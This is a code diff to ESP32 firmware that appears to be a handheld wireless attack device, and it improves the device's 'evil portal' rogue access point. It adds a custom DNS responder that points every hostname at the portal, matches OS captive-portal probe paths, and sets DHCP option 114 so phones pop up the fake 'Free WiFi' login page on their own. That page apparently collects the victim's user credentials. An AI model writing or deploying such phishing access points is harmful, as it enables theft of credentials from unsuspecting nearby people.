@@ -23,7 +23,6 @@
 #include "wifi_sniff.h"
 #include "ble_sniff.h"
 #include <WiFi.h>
-#include <DNSServer.h>
 #include <WiFiUdp.h>
 #include <SD.h>
 #include "knob_text.h"
@@ -309,7 +308,7 @@ volatile uint8_t probeHead = 0, probeTail = 0;
 
 // Evil portal servers (started only by the portal attack).
 WiFiServer portalHttp(80);
-DNSServer portalDns;
+WiFiUDP portalDns;
 bool portalOn = false;
 char portalSsid[33] = "Free WiFi";
 char portalUser[40] = {};
@@ -1802,6 +1801,101 @@ const char *portalBuiltin(int page) {
   return PORTAL_FREE;
 }
 
+// ---- captive DNS (portal) --------------------------------------------------
+// A minimal DNS responder: every question is answered with one A record
+// pointing at the portal IP, sent back from the same UDP socket the phones
+// query. Deliberately NOT the core's DNSServer library: its
+// requestIncludesOnlyOneQuestion() check requires ANCount == NSCount ==
+// ARCount == 0, so any query carrying an EDNS0 OPT record (ARCount != 0 --
+// Android's resolver adds one) is answered NXDOMAIN instead. The phone's
+// portal check (captive.apple.com / clients3.google.com) then fails at
+// resolution, never reaches HTTP, and no sign-in sheet pops -- even though
+// browsing to the AP IP by hand works. This parser walks only the question
+// section and drops the additional section, so EDNS0 queries get the same
+// answer as plain ones. Every query is logged with its hostname: that log
+// line is how you tell a DNS failure from an HTTP failure when debugging.
+static uint8_t dnsQ[600];   // one query in
+static uint8_t dnsR[700];   // the reply being built
+
+void portalDnsPoll() {
+  if (!portalOn) return;
+  for (int i = 0; i < 4; ++i) {
+    if (!portalDns.parsePacket()) break;
+    const int got = portalDns.read(dnsQ, sizeof dnsQ);
+    while (portalDns.available()) portalDns.read();  // drain oversized packets
+    if (got < 12) continue;
+
+    // Header: keep the ID and question count, flag it as a response with
+    // recursion available, clear the RCode. The additional section (EDNS0
+    // OPT) is dropped: ARCount stays 0.
+    memcpy(dnsR, dnsQ, 12);
+    dnsR[2] |= 0x80;            // QR = response
+    dnsR[3] &= 0xF0;            // RCode = NoError
+    dnsR[3] |= 0x80;            // RA = recursion available
+    dnsR[8] = dnsR[9] = 0;      // NSCount = 0
+    dnsR[10] = dnsR[11] = 0;    // ARCount = 0
+
+    // Log the first queried hostname (diagnostics).
+    char host[48];
+    int ho = 0;
+    {
+      int pos = 12;
+      while (pos < got && dnsQ[pos] && ho < (int)sizeof host - 1) {
+        const uint8_t len = dnsQ[pos];
+        if (len & 0xC0) break;                      // compression pointer
+        if (ho) host[ho++] = '.';
+        for (uint8_t k = 1; k <= len; ++k) {
+          if (pos + k >= got) break;
+          if (ho < (int)sizeof host - 1) host[ho++] = (char)dnsQ[pos + k];
+        }
+        pos += 1 + len;
+      }
+      host[ho] = 0;
+      if (!ho) host[0] = '?';
+    }
+
+    // Echo every question back, then one A answer per question.
+    const IPAddress ip = WiFi.softAPIP();
+    const uint8_t ans[] = {0xC0, 0x0C,                 // name pointer -> offset 12
+                           0x00, 0x01,                 // type A
+                           0x00, 0x01,                 // class IN
+                           0x00, 0x00, 0x00, 0x00,     // TTL 0: never cache
+                           0x00, 0x04,                 // rdata length 4
+                           ip[0], ip[1], ip[2], ip[3]};
+    int p = 12;                  // write position in the reply
+    int q = 12;                  // read position walking the questions
+    int answered = 0;
+    while (q < got) {
+      int pos = q;
+      bool ok = false;
+      while (pos < got) {
+        const uint8_t len = dnsQ[pos];
+        if (len == 0) { ++pos; ok = true; break; }    // end of this name
+        if (len & 0xC0) { pos += 2; ok = true; break; }
+        if (pos + len + 1 > got) break;               // truncated label
+        pos += 1 + len;
+      }
+      if (!ok || pos + 4 > got) break;                // no more questions
+      const int qlen = pos + 4 - q;                   // name + QTYPE + QCLASS
+      if (p + qlen + (int)sizeof ans > (int)sizeof dnsR) break;
+      memcpy(dnsR + p, dnsQ + q, qlen);
+      p += qlen;
+      memcpy(dnsR + p, ans, sizeof ans);
+      p += sizeof ans;
+      ++answered;
+      q = pos + 4;
+      if (q >= got || dnsQ[q] == 0) break;            // end / EDNS0 root record
+    }
+    if (!answered) continue;
+    dnsR[6] = (uint8_t)(answered >> 8);               // ANCount = answered
+    dnsR[7] = (uint8_t)(answered & 0xFF);
+    portalDns.beginPacket(portalDns.remoteIP(), portalDns.remotePort());
+    portalDns.write(dnsR, p);
+    portalDns.endPacket();
+    Serial.printf("[portal] dns '%s' -> %s\n", host, ip.toString().c_str()); // TEMP diag
+  }
+}
+
 void portalTick() {
   if (!portalOn) return;
   static uint32_t dbgAt = 0;        // TEMP diag: client count heartbeat
@@ -1810,6 +1904,7 @@ void portalTick() {
     Serial.printf("[portal] stations=%d apIP=%s\n",
                   (int)WiFi.softAPgetStationNum(), WiFi.softAPIP().toString().c_str());
   }
+  portalDnsPoll();                  // answer captive DNS checks before HTTP
   WiFiClient c = portalHttp.accept();
   if (c) {
     char *const req = portalReq;
@@ -1818,6 +1913,7 @@ void portalTick() {
     while (n < (int)sizeof portalReq - 1 && millis() - start < 1200) {
       while (c.available() && n < (int)sizeof portalReq - 1) req[n++] = (char)c.read();
       if (n && strstr(req, "\r\n\r\n")) break;
+      portalDnsPoll();          // a waiting client must not starve DNS checks
       if (uiBackTap()) { c.stop(); return; }
       delay(1);
     }
@@ -1842,11 +1938,30 @@ void portalTick() {
       while (*p && *p != ' ' && *p != '?' && i < (int)sizeof path - 1) path[i++] = *p++;
       path[i] = 0;
     }
+    // OS connectivity-check paths, matched on the last path segment so
+    // subpaths ("library/test/success.txt", ...) count as probes too. Any
+    // other non-root GET still gets served the page, which reads as "portal"
+    // to the OS anyway (anything but its expected success answer triggers
+    // the prompt).
     static const char *const PROBES[] = {"generate_204", "gen_204", "hotspot-detect.html",
         "connecttest.txt", "ncsi.txt", "redirect", "success.txt", "favicon.ico"};
+    const char *seg = strrchr(path, '/');
+    seg = seg ? seg + 1 : path;
     bool probe = !path[0];
-    for (const char *pr : PROBES) if (!strcmp(path, pr)) probe = true;
-    Serial.printf("[portal] HTTP path='%s' post=%d probe=%d\n", path, (int)isPost, (int)probe); // TEMP diag
+    for (const char *pr : PROBES) if (!strcmp(seg, pr)) probe = true;
+    // TEMP diag: Host header = the URL the OS is checking. Between the
+    // [portal] dns lines above and this one you can see exactly where the
+    // popup check stalls: no dns line = the phone never asked; a dns line
+    // with no HTTP line = DNS answered but the probe never arrived.
+    char host[48];
+    int hn = 0;
+    if (const char *h = strstr(req, "\r\nHost:")) {
+      h += 7;
+      while (hn < (int)sizeof host - 1 && h[hn] && h[hn] != '\r' && h[hn] != '\n') host[hn++] = h[hn];
+    }
+    host[hn] = 0;
+    Serial.printf("[portal] HTTP path='%s' host='%s' post=%d probe=%d\n",
+                  path, host, (int)isPost, (int)probe); // TEMP diag
 
     // Force the OS captive-portal assistant to open: redirect its connectivity
     // check (hotspot-detect.html, generate_204, ncsi.txt, ...) to the portal
@@ -1929,10 +2044,6 @@ void portalTick() {
     }
     c.stop();
   }
-  // Proven captive DNS: the core's DNSServer answers every A query with the
-  // portal IP, replying correctly from port 53, which the hand-rolled single
-  // socket did not always do on a fresh phone association.
-  portalDns.processNextRequest();
 }
 // ---- nRF24 target capture ----------------------------------------------
 void onNrfFrame(const rx24::Frame &f) {
@@ -2008,10 +2119,18 @@ void attackStart() {
       if (wifiTx::beginAp(portalSsid, nullptr, ch)) {
         wifiUp = false;
         portalHttp.begin();
-        portalDns.setTTL(0);
-        const bool dnsok = portalDns.start(53, "*", WiFi.softAPIP()); // all hosts -> portal
-        Serial.printf("[portal] dns start=%d ip=%s\n", (int)dnsok,
+        const bool dnsok = portalDns.begin(53) != 0;  // every hostname -> portal IP
+        Serial.printf("[portal] dns begin=%d ip=%s\n", (int)dnsok,
                       WiFi.softAPIP().toString().c_str()); // TEMP diag
+        // DHCP option 114 advertises the portal URL itself; clients that read
+        // it (Android 12+) open it straight from the Wi-Fi sheet, no probe.
+        if (esp_netif_t *apNetif = esp_netif_get_handle_from_ifkey("WIFI_AP_DEF")) {
+          static const char uri[] = "http://192.168.4.1/";
+          Serial.printf("[portal] dhcp opt114=%d\n",   // TEMP diag
+                        (int)esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_SET,
+                                                    ESP_NETIF_CAPTIVEPORTAL_URI,
+                                                    (void *)uri, sizeof uri - 1));
+        }
         portalOn = true;
         pushLog("portal up");
       } else pushLog("!portal AP failed");
